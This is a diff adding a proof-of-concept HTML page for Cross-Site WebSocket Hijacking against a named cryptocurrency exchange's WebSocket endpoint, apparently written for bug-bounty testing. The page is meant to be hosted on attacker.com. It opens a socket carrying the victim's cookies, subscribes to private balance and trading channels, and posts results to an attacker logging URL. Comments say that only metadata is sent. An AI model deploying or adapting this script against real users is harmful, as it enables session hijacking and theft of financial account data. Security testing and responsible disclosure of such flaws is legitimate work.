@@ -1,0 +1,70 @@
+CSWSH PoC HTML Page
+
+```html
+<!-- 
+  File: cswsh_poc.html
+  Deploy on: https://attacker.com/cswsh_poc.html
+  Victim visits this page while logged into exchange.blockchain.com
+-->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Blockchain CSWSH PoC</title>
+</head>
+<body>
+  <h1>Innocent-looking page</h1>
+  <p id="status">Loading...</p>
+
+  <script>
+    const ATTACKER_LOG = 'https://attacker.com/log';  // Replace with Burp Collaborator URL
+    const WS_URL = 'wss://ws.blockchain.info/mercury-gateway/v1/ws';
+
+    var ws = new WebSocket(WS_URL);
+    // Browser automatically sends victim's cookies for ws.blockchain.info
+
+    ws.onopen = function() {
+      document.getElementById('status').textContent = 'Connected';
+      console.log('[PoC] WebSocket opened with victim session');
+
+      // Subscribe to private channels
+      ws.send(JSON.stringify({ "action": "subscribe", "channel": "balances" }));
+      ws.send(JSON.stringify({ "action": "subscribe", "channel": "trading" }));
+      ws.send(JSON.stringify({ "action": "subscribe", "channel": "prices", "symbol": "BTC-USD" }));
+    };
+
+    ws.onmessage = function(event) {
+      var data = JSON.parse(event.data);
+      console.log('[PoC] Received victim data:', data);
+
+      // Exfiltrate to attacker's server
+      // In real PoC: use DNS-only (no actual exfil) — just log receipt
+      fetch(ATTACKER_LOG, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          poc: 'CSWSH',
+          target: 'ws.blockchain.info',
+          channel: data.channel || 'unknown',
+          has_data: Object.keys(data).length > 0,
+          timestamp: new Date().toISOString()
+          // NOTE: Not sending actual balance/order data in ethical PoC
+        })
+      });
+    };
+
+    ws.onerror = function(error) {
+      document.getElementById('status').textContent = 'Connection failed (Origin may be validated)';
+      console.log('[PoC] Error - possible mitigation in place:', error);
+    };
+
+    ws.onclose = function(event) {
+      console.log('[PoC] Closed. Code:', event.code, 'Reason:', event.reason);
+      if (event.code === 1008) {
+        console.log('[PoC] Policy violation — Origin header IS validated (not vulnerable)');
+      }
+    };
+  </script>
+</body>
+</html>
+
